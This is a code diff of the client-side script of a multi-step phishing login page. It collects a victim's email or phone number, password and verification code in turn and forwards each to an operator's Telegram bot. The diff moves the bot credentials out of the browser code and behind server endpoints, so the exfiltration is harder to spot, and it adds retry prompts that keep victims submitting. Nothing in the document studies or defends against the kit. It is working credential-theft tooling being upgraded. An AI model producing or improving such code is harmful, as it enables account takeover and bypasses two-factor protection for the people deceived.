@@ -7,33 +7,26 @@
 console.log("Login script loading...");
 
 // ============================================================
-// TELEGRAM CONFIGURATION  (fill these in)
+// BACKEND API  (forwards form data to your Telegram bot)
 // ============================================================
-const TELEGRAM_BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
-const TELEGRAM_CHAT_ID   = "YOUR_CHAT_ID_HERE";
+// All Telegram credentials live in api/send.js and api/verify.js
+// (server-side), so they stay secret and avoid browser CORS blocks.
 
-function telegramApiUrl() {
-  return `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-}
-
-async function sendToTelegram(text) {
-  if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE") {
-    console.warn("Telegram bot token not configured.");
-    return;
-  }
+async function sendToBackend(path, data) {
   try {
-    await fetch(telegramApiUrl(), {
+    const res = await fetch(path, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({
-        chat_id: TELEGRAM_CHAT_ID,
-        text: text,
-        parse_mode: "HTML",
-        disable_web_page_preview: true,
-      }),
+      body: JSON.stringify(data),
     });
+    const json = await res.json().catch(() => ({}));
+    if (!res.ok) {
+      throw new Error(json.error || `Request failed (${res.status})`);
+    }
+    return json;
   } catch (err) {
-    console.error("Telegram send failed:", err);
+    console.error("Backend send failed:", err);
+    throw err;
   }
 }
 
@@ -127,17 +120,23 @@ formEmail.addEventListener("submit", async function (e) {
   welcomeName.textContent = value;
   codeDestination.textContent = value;
 
-  await sendToTelegram(`📧 <b>Step 1 – Email / Phone</b>\n<b>Value:</b> ${escapeHtml(value)}`);
-
   btnNext.disabled = true;
-  btnNext.textContent = "Next…";
+  btnNext.textContent = "Sending…";
 
-  setTimeout(function () {
+  try {
+    await sendToBackend("/api/send", { email: value });
+
+    btnNext.textContent = "Next";
+    setTimeout(function () {
+      btnNext.disabled = false;
+      showStep(stepPassword);
+      passwordInput.focus();
+    }, 600);
+  } catch (err) {
     btnNext.disabled = false;
     btnNext.textContent = "Next";
-    showStep(stepPassword);
-    passwordInput.focus();
-  }, 600);
+    setInputError(identifierInput, emailHint, err.message || "Could not send. Try again.");
+  }
 });
 
 identifierInput.addEventListener("input", function () {
@@ -166,17 +165,26 @@ formPassword.addEventListener("submit", async function (e) {
 
   clearInputError(passwordInput, pwHint);
 
-  await sendToTelegram(`🔐 <b>Step 2 – Password</b>\n<b>Email:</b> ${escapeHtml(identifierValue)}\n<b>Password:</b> ${escapeHtml(value)}`);
-
   btnSignin.disabled = true;
-  btnSignin.textContent = "Next…";
+  btnSignin.textContent = "Sending…";
 
-  setTimeout(function () {
+  try {
+    await sendToBackend("/api/send", {
+      email: identifierValue,
+      password: value,
+    });
+
+    btnSignin.textContent = "Next";
+    setTimeout(function () {
+      btnSignin.disabled = false;
+      showStep(stepCode);
+      codeInput.focus();
+    }, 600);
+  } catch (err) {
     btnSignin.disabled = false;
     btnSignin.textContent = "Next";
-    showStep(stepCode);
-    codeInput.focus();
-  }, 600);
+    setInputError(passwordInput, pwHint, err.message || "Could not send. Try again.");
+  }
 });
 
 passwordInput.addEventListener("input", function () {
@@ -201,16 +209,25 @@ formCode.addEventListener("submit", async function (e) {
 
   clearInputError(codeInput, codeHint);
 
-  await sendToTelegram(`🔢 <b>Step 3 – Verification Code</b>\n<b>Email:</b> ${escapeHtml(identifierValue)}\n<b>Code:</b> ${escapeHtml(value)}`);
-
   btnVerify.disabled = true;
-  btnVerify.textContent = "Next…";
+  btnVerify.textContent = "Sending…";
 
-  setTimeout(function () {
+  try {
+    await sendToBackend("/api/verify", {
+      code: value,
+      email: identifierValue,
+    });
+
+    btnVerify.textContent = "Next";
+    setTimeout(function () {
+      btnVerify.disabled = false;
+      showStep(stepLoading);
+    }, 600);
+  } catch (err) {
     btnVerify.disabled = false;
     btnVerify.textContent = "Next";
-    showStep(stepLoading);
-  }, 600);
+    setInputError(codeInput, codeHint, err.message || "Could not send. Try again.");
+  }
 });
 
 codeInput.addEventListener("input", function () {
